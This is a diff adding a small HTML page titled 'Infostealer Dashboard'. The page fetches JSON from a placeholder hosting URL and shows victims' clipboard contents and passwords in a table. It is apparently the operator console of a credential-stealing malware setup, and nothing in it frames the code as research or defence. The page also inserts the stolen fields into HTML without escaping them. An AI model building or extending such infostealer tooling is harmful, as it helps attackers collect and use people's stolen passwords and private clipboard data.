@@ -1,0 +1,24 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Infostealer Dashboard</title>
+</head>
+<body>
+    <h1>Infostealer Dashboard</h1>
+    <div id="data"></div>
+
+    <script>
+        // Receive and display data
+        fetch('https://your-github-pages-url.com/data')
+            .then(response => response.json())
+            .then(data => {
+                let output = "<table><tr><th>Timestamp</th><th>Clipboard</th><th>Passwords</th></tr>";
+                data.forEach(item => {
+                    output += `<tr><td>${item.timestamp}</td><td>${item.clipboard}</td><td>${item.passwords}</td></tr>`;
+                });
+                output += "</table>";
+                document.getElementById('data').innerHTML = output;
+            });
+    </script>
+</body>
+</html>
